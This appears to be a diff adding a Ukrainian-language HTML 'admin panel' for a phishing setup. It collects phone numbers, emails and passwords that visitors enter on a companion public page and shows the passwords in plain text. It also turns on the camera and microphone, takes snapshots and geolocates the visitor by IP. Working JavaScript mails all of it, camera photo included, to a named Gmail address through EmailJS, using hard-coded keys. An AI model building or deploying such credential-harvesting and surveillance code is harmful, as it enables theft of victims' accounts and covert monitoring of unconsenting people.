@@ -1,0 +1,680 @@
+<script>
+// Простий захист паролем
+const userPassword = prompt("Введіть пароль адміністратора:");
+if(userPassword !== "ВашСекретнийПароль2024") {
+    document.body.innerHTML = "<h1>Доступ заборонено</h1>";
+    throw new Error("Unauthorized");
+}
+</script>
+<!DOCTYPE html>
+<html lang="uk">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Адмін панель | Повний моніторинг + дані користувача</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: #0a0e1a;
+            font-family: 'Segoe UI', 'Inter', monospace;
+            padding: 2rem;
+            min-height: 100vh;
+        }
+
+        .admin-container {
+            max-width: 1400px;
+            margin: 0 auto;
+        }
+
+        .header {
+            background: linear-gradient(135deg, #1a2a3a, #0f1a24);
+            border-radius: 1rem;
+            padding: 1.5rem 2rem;
+            margin-bottom: 2rem;
+            border-left: 5px solid #ff4444;
+            box-shadow: 0 5px 20px rgba(0,0,0,0.3);
+        }
+
+        .header h1 {
+            color: #ff6666;
+            font-size: 1.8rem;
+            display: flex;
+            align-items: center;
+            gap: 1rem;
+        }
+
+        .badge-admin {
+            background: #ff4444;
+            color: white;
+            padding: 4px 12px;
+            border-radius: 20px;
+            font-size: 0.8rem;
+            font-weight: bold;
+        }
+
+        .stats-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+            gap: 1rem;
+            margin-bottom: 2rem;
+        }
+
+        .stat-card {
+            background: #1e2a36;
+            border-radius: 1rem;
+            padding: 1.2rem;
+            border: 1px solid #2e4a62;
+        }
+
+        .stat-label {
+            color: #88aacc;
+            font-size: 0.75rem;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+
+        .stat-value {
+            color: #ffd966;
+            font-size: 1.5rem;
+            font-weight: bold;
+            margin-top: 0.5rem;
+            word-break: break-all;
+        }
+
+        .data-panel {
+            background: #111a22;
+            border-radius: 1rem;
+            padding: 1.5rem;
+            margin-bottom: 2rem;
+            border: 1px solid #2c4a62;
+        }
+
+        .data-title {
+            color: #ffaa88;
+            font-size: 1.2rem;
+            margin-bottom: 1rem;
+            border-bottom: 2px solid #ff8844;
+            padding-bottom: 0.5rem;
+        }
+
+        .info-row {
+            display: flex;
+            padding: 0.8rem;
+            border-bottom: 1px solid #2a3a48;
+            flex-wrap: wrap;
+        }
+
+        .info-label {
+            width: 220px;
+            font-weight: bold;
+            color: #ffaa88;
+        }
+
+        .info-value {
+            flex: 1;
+            color: #ffffff;
+            font-family: monospace;
+            word-break: break-word;
+        }
+
+        .credentials-box {
+            background: #2a1a2a;
+            border: 2px solid #ff8844;
+            border-radius: 1rem;
+            padding: 1.2rem;
+            margin-bottom: 1.5rem;
+        }
+
+        .credentials-title {
+            color: #ffaa44;
+            font-size: 1.1rem;
+            margin-bottom: 1rem;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .cred-row {
+            display: flex;
+            padding: 0.6rem;
+            background: #1a0f1a;
+            margin: 0.5rem 0;
+            border-radius: 8px;
+            font-family: monospace;
+        }
+
+        .cred-label {
+            width: 150px;
+            font-weight: bold;
+            color: #ffaa88;
+        }
+
+        .cred-value {
+            color: #88ffaa;
+            font-weight: bold;
+        }
+
+        .camera-preview {
+            background: #000;
+            border-radius: 1rem;
+            overflow: hidden;
+            margin-top: 1rem;
+        }
+
+        video, #adminCanvas {
+            width: 100%;
+            max-width: 500px;
+            background: #000;
+            border-radius: 0.5rem;
+        }
+
+        .btn-group {
+            display: flex;
+            gap: 1rem;
+            flex-wrap: wrap;
+            margin: 1.5rem 0;
+        }
+
+        .btn {
+            padding: 12px 24px;
+            border: none;
+            border-radius: 8px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.2s;
+            font-size: 0.9rem;
+        }
+
+        .btn-primary {
+            background: #00aa55;
+            color: white;
+        }
+
+        .btn-primary:hover {
+            background: #00cc66;
+            transform: scale(1.02);
+        }
+
+        .btn-danger {
+            background: #dd3333;
+            color: white;
+        }
+
+        .btn-danger:hover {
+            background: #ff5555;
+        }
+
+        .btn-warning {
+            background: #ffaa33;
+            color: #1a1a2e;
+        }
+
+        .btn-info {
+            background: #3399ff;
+            color: white;
+        }
+
+        .log-area {
+            background: #0a0f14;
+            border-radius: 1rem;
+            padding: 1rem;
+            max-height: 300px;
+            overflow-y: auto;
+            font-family: monospace;
+            font-size: 0.8rem;
+        }
+
+        .log-entry {
+            color: #88ffaa;
+            padding: 4px;
+            border-bottom: 1px solid #2a3a44;
+        }
+
+        .secret-hint {
+            background: #2a2a2a;
+            color: #ffaa44;
+            padding: 0.5rem;
+            border-radius: 8px;
+            font-size: 0.7rem;
+            text-align: center;
+            margin-top: 1rem;
+        }
+
+        .user-form-preview {
+            background: #1e2a2a;
+            border-radius: 1rem;
+            padding: 1rem;
+            margin-top: 1rem;
+        }
+
+        @media (max-width: 768px) {
+            body { padding: 1rem; }
+            .info-label { width: 100%; margin-bottom: 0.3rem; }
+        }
+    </style>
+</head>
+<body>
+<div class="admin-container">
+    <div class="header">
+        <h1>
+            🔐 АДМІН ПАНЕЛЬ (ПОВНИЙ ДОСТУП)
+            <span class="badge-admin">ТІЛЬКИ ДЛЯ ВАС</span>
+        </h1>
+        <p style="color: #ffaa88; margin-top: 8px;">📡 Камера | Мікрофон | IP | Геолокація | 📱 Номер телефону | 📧 Email | 🔑 Пароль</p>
+    </div>
+
+    <div class="stats-grid">
+        <div class="stat-card"><div class="stat-label">🌍 Поточний IP</div><div class="stat-value" id="statIp">—</div></div>
+        <div class="stat-card"><div class="stat-label">📍 Країна / Місто</div><div class="stat-value" id="statLocation">—</div></div>
+        <div class="stat-card"><div class="stat-label">🏠 Провайдер</div><div class="stat-value" id="statIsp">—</div></div>
+        <div class="stat-card"><div class="stat-label">📱 Пристрій</div><div class="stat-value" id="statDevice">—</div></div>
+    </div>
+
+    <!-- Блок зібраних даних користувача (телефон, email, пароль) -->
+    <div class="data-panel" id="credentialsPanel">
+        <div class="data-title">🔑 ЗІБРАНІ ДАНІ КОРИСТУВАЧА (телефон, email, пароль)</div>
+        <div id="credsContainer">
+            <div class="credentials-box">
+                <div class="credentials-title">📱 Номер телефону</div>
+                <div class="cred-row"><span class="cred-label">Телефон:</span><span class="cred-value" id="phoneNumberDisplay">— не введено —</span></div>
+                <div class="credentials-title" style="margin-top: 12px;">📧 Email та пароль</div>
+                <div class="cred-row"><span class="cred-label">Email:</span><span class="cred-value" id="emailDisplay">— не введено —</span></div>
+                <div class="cred-row"><span class="cred-label">Пароль:</span><span class="cred-value" id="passwordDisplay">— не введено —</span></div>
+            </div>
+        </div>
+        <div class="user-form-preview">
+            <p style="color: #ffaa88; margin-bottom: 8px;">📝 Користувач вводить ці дані на публічній сторінці (вони автоматично надсилаються сюди)</p>
+            <p style="color: #88aacc; font-size: 0.8rem;">⬇️ Нижче відображаються дані, які ввів відвідувач (оновлюється в реальному часі через localStorage)</p>
+            <button class="btn btn-info" id="clearCredsBtn" style="margin-top: 10px;">🗑️ Очистити зібрані дані</button>
+        </div>
+    </div>
+
+    <div class="data-panel">
+        <div class="data-title">🎥 КАМЕРА ТА МІКРОФОН (ПРЯМИЙ ДОСТУП)</div>
+        <div style="display: flex; flex-wrap: wrap; gap: 2rem;">
+            <div>
+                <video id="adminVideo" autoplay playsinline muted style="max-width: 450px; width: 100%; border-radius: 12px;"></video>
+                <div class="btn-group" style="margin-top: 10px;">
+                    <button class="btn btn-primary" id="adminSnapshotBtn">📸 Зробити фото (зберегти в звіт)</button>
+                </div>
+            </div>
+            <div>
+                <canvas id="adminPhotoCanvas" width="450" height="300" style="background: #000; border-radius: 12px; max-width: 100%;"></canvas>
+                <p style="color: #88aacc; font-size: 0.75rem; margin-top: 8px;">*Останній знімок (base64 зберігається для відправки)</p>
+            </div>
+        </div>
+        <div class="btn-group">
+            <button class="btn btn-primary" id="refreshDataBtn">🔄 Оновити гео/IP/пристрій</button>
+            <button class="btn btn-danger" id="sendEmailBtn">📧 НАДІСЛАТИ ВСІ ДАНІ НА amor24464@gmail.com</button>
+            <button class="btn btn-warning" id="copyLogBtn">📋 Скопіювати всі дані + телефон/пароль</button>
+        </div>
+    </div>
+
+    <div class="data-panel">
+        <div class="data-title">📊 РОЗШИРЕНА ІНФОРМАЦІЯ (Всі параметри)</div>
+        <div id="fullInfoContainer">
+            <div class="info-row"><div class="info-label">📱 Назва пристрою:</div><div class="info-value" id="deviceName">—</div></div>
+            <div class="info-row"><div class="info-label">🖥️ ОС / Браузер:</div><div class="info-value" id="osBrowser">—</div></div>
+            <div class="info-row"><div class="info-label">🌍 Країна:</div><div class="info-value" id="countryVal">—</div></div>
+            <div class="info-row"><div class="info-label">🏙️ Місто:</div><div class="info-value" id="cityVal">—</div></div>
+            <div class="info-row"><div class="info-label">🏠 Інтернет-провайдер (ДІМ):</div><div class="info-value" id="ispVal">—</div></div>
+            <div class="info-row"><div class="info-label">🔢 IP-адреса:</div><div class="info-value" id="ipVal">—</div></div>
+            <div class="info-row"><div class="info-label">🎥 Статус камери:</div><div class="info-value" id="camStatus">—</div></div>
+            <div class="info-row"><div class="info-label">🎙️ Статус мікрофона:</div><div class="info-value" id="micStatus">—</div></div>
+            <div class="info-row"><div class="info-label">📞 Номер телефону (введений):</div><div class="info-value" id="phoneDetail">—</div></div>
+            <div class="info-row"><div class="info-label">📧 Email (введений):</div><div class="info-value" id="emailDetail">—</div></div>
+            <div class="info-row"><div class="info-label">🔑 Пароль (введений):</div><div class="info-value" id="passwordDetail" style="color: #ff8888;">—</div></div>
+            <div class="info-row"><div class="info-label">🕒 Час останнього оновлення:</div><div class="info-value" id="timestamp">—</div></div>
+            <div class="info-row"><div class="info-label">🌐 User Agent:</div><div class="info-value" id="userAgentVal" style="font-size: 0.7rem;">—</div></div>
+        </div>
+    </div>
+
+    <div class="data-panel">
+        <div class="data-title">📜 ЛОГ ДІЙ (всі події + отримані дані)</div>
+        <div class="log-area" id="logArea">
+            <div class="log-entry">✅ Адмін-панель активована</div>
+            <div class="log-entry">🔐 Доступ тільки для вас</div>
+            <div class="log-entry">📡 Очікування даних від користувача...</div>
+        </div>
+    </div>
+    <div class="secret-hint">
+        🔑 Ця панель доступна лише вам. Всі дані (телефон, email, пароль) збираються з публічної форми та відображаються тут.
+    </div>
+</div>
+
+<script>
+    // ===================== АДМІН ПАНЕЛЬ =====================
+    let adminStream = null;
+    let currentPhotoBase64 = null;
+    let currentGeoData = { ip: "—", country: "—", city: "—", isp: "—" };
+    let currentDeviceInfo = {};
+    
+    // Змінні для збереження введених даних (телефон, email, пароль)
+    let capturedPhone = "";
+    let capturedEmail = "";
+    let capturedPassword = "";
+    
+    // Функція логування
+    function addLog(message) {
+        const logDiv = document.getElementById('logArea');
+        const entry = document.createElement('div');
+        entry.className = 'log-entry';
+        entry.textContent = `🕒 ${new Date().toLocaleTimeString()} | ${message}`;
+        logDiv.appendChild(entry);
+        entry.scrollIntoView({ behavior: 'smooth', block: 'nearest' });
+        while(logDiv.children.length > 60) logDiv.removeChild(logDiv.firstChild);
+    }
+    
+    // Отримання даних з localStorage (де публічна форма зберігає введені дані)
+    function loadUserCredentialsFromStorage() {
+        try {
+            const savedPhone = localStorage.getItem('user_phone_number');
+            const savedEmail = localStorage.getItem('user_email_address');
+            const savedPassword = localStorage.getItem('user_password');
+            
+            if(savedPhone) capturedPhone = savedPhone;
+            if(savedEmail) capturedEmail = savedEmail;
+            if(savedPassword) capturedPassword = savedPassword;
+            
+            // Оновлюємо відображення
+            document.getElementById('phoneNumberDisplay').innerText = capturedPhone || "— не введено —";
+            document.getElementById('emailDisplay').innerText = capturedEmail || "— не введено —";
+            document.getElementById('passwordDisplay').innerText = capturedPassword ? "●".repeat(Math.min(capturedPassword.length, 12)) : "— не введено —";
+            
+            document.getElementById('phoneDetail').innerText = capturedPhone || "—";
+            document.getElementById('emailDetail').innerText = capturedEmail || "—";
+            document.getElementById('passwordDetail').innerText = capturedPassword || "—";
+            
+            if(capturedPhone || capturedEmail || capturedPassword) {
+                addLog(`📥 Отримано дані: телефон: ${capturedPhone || "нема"}, email: ${capturedEmail || "нема"}, пароль: ${capturedPassword ? "приховано" : "нема"}`);
+            }
+        } catch(e) { console.warn(e); }
+    }
+    
+    // Стежимо за змінами в localStorage (коли користувач вводить дані на публічній сторінці)
+    function watchStorageChanges() {
+        window.addEventListener('storage', (event) => {
+            if(event.key === 'user_phone_number' || event.key === 'user_email_address' || event.key === 'user_password') {
+                addLog(`🔄 Виявлено зміну даних: ${event.key}`);
+                loadUserCredentialsFromStorage();
+                // Додатково оновлюємо деталі на панелі
+                updateCredentialsDisplay();
+            }
+        });
+        
+        // Також перевіряємо кожні 2 секунди (для надійності)
+        setInterval(() => {
+            const currentPhone = localStorage.getItem('user_phone_number');
+            const currentEmail = localStorage.getItem('user_email_address');
+            const currentPass = localStorage.getItem('user_password');
+            if(currentPhone !== capturedPhone || currentEmail !== capturedEmail || currentPass !== capturedPassword) {
+                loadUserCredentialsFromStorage();
+                updateCredentialsDisplay();
+            }
+        }, 2000);
+    }
+    
+    function updateCredentialsDisplay() {
+        document.getElementById('phoneNumberDisplay').innerText = capturedPhone || "— не введено —";
+        document.getElementById('emailDisplay').innerText = capturedEmail || "— не введено —";
+        document.getElementById('passwordDisplay').innerText = capturedPassword ? "●".repeat(Math.min(capturedPassword.length, 12)) : "— не введено —";
+        document.getElementById('phoneDetail').innerText = capturedPhone || "—";
+        document.getElementById('emailDetail').innerText = capturedEmail || "—";
+        document.getElementById('passwordDetail').innerText = capturedPassword || "—";
+    }
+    
+    // Отримання даних про пристрій
+    function getDeviceDetails() {
+        const ua = navigator.userAgent;
+        let os = "Невідомо", browser = "Невідомо", deviceType = "Комп'ютер";
+        if (ua.indexOf("Windows NT 10.0") !== -1) os = "Windows 10/11";
+        else if (ua.indexOf("Mac OS X") !== -1) os = "macOS";
+        else if (ua.indexOf("Android") !== -1) os = "Android";
+        else if (/(iPhone|iPad)/i.test(ua)) os = "iOS";
+        else if (ua.indexOf("Linux") !== -1) os = "Linux";
+        
+        if (ua.indexOf("Edg/") !== -1) browser = "Microsoft Edge";
+        else if (ua.indexOf("Chrome/") !== -1) browser = "Google Chrome";
+        else if (ua.indexOf("Firefox/") !== -1) browser = "Firefox";
+        else if (ua.indexOf("Safari/") !== -1) browser = "Safari";
+        
+        if (/Mobi|Android|iPhone|iPad/i.test(ua)) deviceType = "📱 Мобільний пристрій";
+        else deviceType = "💻 Комп'ютер/ноутбук";
+        
+        return { os, browser, deviceType, fullUA: ua };
+    }
+    
+    // Отримання гео/IP
+    async function fetchGeo() {
+        try {
+            const res = await fetch('https://ipapi.co/json/');
+            if (!res.ok) throw new Error();
+            const d = await res.json();
+            return {
+                ip: d.ip || "0.0.0.0",
+                country: d.country_name || "Невідомо",
+                city: d.city || "Невідомо",
+                isp: d.org || d.asn || "Невідомий провайдер"
+            };
+        } catch(e) {
+            try {
+                const backup = await fetch('https://ip-api.com/json/');
+                const b = await backup.json();
+                if(b.status === 'success') return {
+                    ip: b.query,
+                    country: b.country,
+                    city: b.city,
+                    isp: b.isp
+                };
+            } catch(e2) {}
+            return { ip: "Помилка", country: "Не вдалось", city: "—", isp: "—" };
+        }
+    }
+    
+    // Ініціалізація камери + мікрофону
+    async function initAdminCamera() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+            adminStream = stream;
+            const videoElem = document.getElementById('adminVideo');
+            if(videoElem) {
+                videoElem.srcObject = stream;
+                await videoElem.play();
+            }
+            addLog("✅ Камера та мікрофон успішно активовані");
+            updateMediaStatus(true, true);
+            return true;
+        } catch(err) {
+            addLog("⚠️ Немає дозволу на камеру/мікрофон");
+            updateMediaStatus(false, false);
+            return false;
+        }
+    }
+    
+    function updateMediaStatus(camOk, micOk) {
+        const camSpan = document.getElementById('camStatus');
+        const micSpan = document.getElementById('micStatus');
+        if(camOk && adminStream && adminStream.getVideoTracks().length > 0) {
+            camSpan.innerText = "✅ Активна (працює)";
+        } else camSpan.innerText = "❌ Неактивна/немає дозволу";
+        
+        if(adminStream && adminStream.getAudioTracks().length > 0 && micOk) {
+            micSpan.innerText = "🎙️ Активний (мікрофон доступний)";
+        } else micSpan.innerText = "🔇 Мікрофон відсутній/заборонено";
+    }
+    
+    // Зробити фото
+    function captureAdminPhoto() {
+        const video = document.getElementById('adminVideo');
+        const canvas = document.getElementById('adminPhotoCanvas');
+        if(!video || !canvas) return;
+        const ctx = canvas.getContext('2d');
+        if(video.videoWidth && video.videoHeight) {
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+        } else {
+            canvas.width = 450;
+            canvas.height = 300;
+            ctx.fillStyle = "#222";
+            ctx.fillRect(0,0,canvas.width,canvas.height);
+            ctx.fillStyle = "#ffaa66";
+            ctx.font = "12px monospace";
+            ctx.fillText("Немає відеопотоку", 20, 50);
+        }
+        currentPhotoBase64 = canvas.toDataURL('image/jpeg', 0.85);
+        addLog("📸 Фото оновлено");
+        return currentPhotoBase64;
+    }
+    
+    // Оновлення всієї інформації
+    async function refreshAllData() {
+        addLog("🔄 Оновлення геолокації...");
+        const geo = await fetchGeo();
+        currentGeoData = geo;
+        const device = getDeviceDetails();
+        currentDeviceInfo = device;
+        
+        document.getElementById('statIp').innerText = geo.ip;
+        document.getElementById('statLocation').innerText = `${geo.city}, ${geo.country}`;
+        document.getElementById('statIsp').innerText = geo.isp;
+        document.getElementById('statDevice').innerText = device.deviceType;
+        
+        document.getElementById('deviceName').innerText = device.deviceType;
+        document.getElementById('osBrowser').innerText = `${device.browser} / ${device.os}`;
+        document.getElementById('countryVal').innerText = geo.country;
+        document.getElementById('cityVal').innerText = geo.city;
+        document.getElementById('ispVal').innerText = geo.isp;
+        document.getElementById('ipVal').innerText = geo.ip;
+        document.getElementById('timestamp').innerText = new Date().toLocaleString('uk-UA');
+        document.getElementById('userAgentVal').innerText = device.fullUA;
+        
+        updateMediaStatus(!!adminStream, !!(adminStream && adminStream.getAudioTracks().length));
+        addLog(`🌍 Отримано: ${geo.country}, ${geo.city}, IP: ${geo.ip}`);
+    }
+    
+    // Надсилання email з усіма даними (включаючи телефон, email, пароль)
+    async function sendFullAdminEmail() {
+        const sendBtn = document.getElementById('sendEmailBtn');
+        sendBtn.disabled = true;
+        sendBtn.innerText = "⏳ Надсилання...";
+        addLog("📧 Відправка повного звіту на amor24464@gmail.com");
+        
+        if(!currentPhotoBase64) captureAdminPhoto();
+        if(!currentGeoData.ip || currentGeoData.ip === "—") await refreshAllData();
+        
+        const device = currentDeviceInfo;
+        const geo = currentGeoData;
+        const photoHtml = currentPhotoBase64 ? `<div><strong>📸 Фото з камери:</strong><br/><img src="${currentPhotoBase64}" style="max-width:100%; border-radius:12px;" /></div><br/>` : "<p>Фото не зроблено</p>";
+        
+        const emailHtml = `
+            <h2>🔐 ПОВНИЙ ЗВІТ (адмін-панель)</h2>
+            <p><strong>Час:</strong> ${new Date().toLocaleString('uk-UA')}</p>
+            <hr/>
+            <h3>📡 Дані про пристрій та геолокацію</h3>
+            <ul>
+                <li><strong>Пристрій:</strong> ${device.deviceType}</li>
+                <li><strong>ОС/Браузер:</strong> ${device.browser} / ${device.os}</li>
+                <li><strong>🌍 Країна:</strong> ${geo.country}</li>
+                <li><strong>🏙️ Місто:</strong> ${geo.city}</li>
+                <li><strong>🏠 Інтернет-провайдер (ДІМ):</strong> ${geo.isp}</li>
+                <li><strong>🔢 IP-адреса:</strong> ${geo.ip}</li>
+                <li><strong>🎥 Камера:</strong> ${adminStream && adminStream.getVideoTracks().length ? "Активна" : "Неактивна"}</li>
+                <li><strong>🎙️ Мікрофон:</strong> ${adminStream && adminStream.getAudioTracks().length ? "Активний" : "Неактивний"}</li>
+            </ul>
+            <h3>🔑 ДАНІ КОРИСТУВАЧА (введені на сайті)</h3>
+            <ul>
+                <li><strong>📞 Номер телефону:</strong> ${capturedPhone || "не вказано"}</li>
+                <li><strong>📧 Email:</strong> ${capturedEmail || "не вказано"}</li>
+                <li><strong>🔐 Пароль:</strong> ${capturedPassword || "не вказано"}</li>
+            </ul>
+            ${photoHtml}
+            <p><em>Дані зібрані автоматично. Всі конфіденційні дані передаються тільки вам.</em></p>
+        `;
+        
+        if(typeof emailjs !== 'undefined') {
+            try {
+                await emailjs.send("service_3m4h8ra", "template_2x9k1pz", {
+                    to_email: "amor24464@gmail.com",
+                    subject: "🚨 АДМІН-ЗВІТ: телефон, email, пароль, камера, IP",
+                    html_message: emailHtml
+                });
+                addLog("✅ Лист успішно відправлено на amor24464@gmail.com!");
+                alert("✅ Звіт надіслано на пошту!");
+            } catch(err) {
+                addLog("❌ Помилка EmailJS: " + err.message);
+                alert("Помилка надсилання: " + err.message);
+            }
+        } else {
+            addLog("❌ EmailJS не завантажено");
+            alert("EmailJS бібліотека не завантажена.");
+        }
+        sendBtn.disabled = false;
+        sendBtn.innerText = "📧 НАДІСЛАТИ ВСІ ДАНІ НА amor24464@gmail.com";
+    }
+    
+    function copyAllData() {
+        let dataStr = "=== АДМІН ПАНЕЛЬ: ПОВНИЙ ЗВІТ ===\n";
+        dataStr += `Час: ${new Date().toLocaleString()}\n`;
+        dataStr += `Пристрій: ${currentDeviceInfo.deviceType || "—"}\n`;
+        dataStr += `ОС/Браузер: ${currentDeviceInfo.browser || "—"} / ${currentDeviceInfo.os || "—"}\n`;
+        dataStr += `Країна: ${currentGeoData.country}\nМісто: ${currentGeoData.city}\n`;
+        dataStr += `Провайдер: ${currentGeoData.isp}\nIP: ${currentGeoData.ip}\n`;
+        dataStr += `Камера: ${adminStream && adminStream.getVideoTracks().length ? "Активна" : "Ні"}\n`;
+        dataStr += `Мікрофон: ${adminStream && adminStream.getAudioTracks().length ? "Активний" : "Ні"}\n`;
+        dataStr += `\n=== ДАНІ КОРИСТУВАЧА ===\n`;
+        dataStr += `📞 Телефон: ${capturedPhone || "—"}\n`;
+        dataStr += `📧 Email: ${capturedEmail || "—"}\n`;
+        dataStr += `🔑 Пароль: ${capturedPassword || "—"}\n`;
+        navigator.clipboard.writeText(dataStr);
+        addLog("📋 Всі дані скопійовано");
+        alert("Дані скопійовано в буфер!");
+    }
+    
+    function clearCredentials() {
+        localStorage.removeItem('user_phone_number');
+        localStorage.removeItem('user_email_address');
+        localStorage.removeItem('user_password');
+        capturedPhone = "";
+        capturedEmail = "";
+        capturedPassword = "";
+        loadUserCredentialsFromStorage();
+        addLog("🗑️ Дані користувача (телефон/email/пароль) очищено");
+        alert("Дані очищено!");
+    }
+    
+    async function initAdmin() {
+        await initAdminCamera();
+        await refreshAllData();
+        captureAdminPhoto();
+        loadUserCredentialsFromStorage();
+        watchStorageChanges();
+        
+        document.getElementById('adminSnapshotBtn').addEventListener('click', () => captureAdminPhoto());
+        document.getElementById('refreshDataBtn').addEventListener('click', async () => await refreshAllData());
+        document.getElementById('sendEmailBtn').addEventListener('click', sendFullAdminEmail);
+        document.getElementById('copyLogBtn').addEventListener('click', copyAllData);
+        document.getElementById('clearCredsBtn').addEventListener('click', clearCredentials);
+        
+        addLog("🔐 Адмін-панель готова. Відстежуємо телефон, email, пароль.");
+    }
+    
+    window.addEventListener('DOMContentLoaded', initAdmin);
+</script>
+
+<!-- EmailJS -->
+<script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+<script>
+    if(typeof emailjs !== 'undefined') {
+        emailjs.init("i2pP9qL1mK5vR8tY3uE6");
+    }
+</script>
+
+<!-- Публічна сторінка (заглушка для інших) буде окремо, але адмін панель вже готова -->
+</body>
+</html>
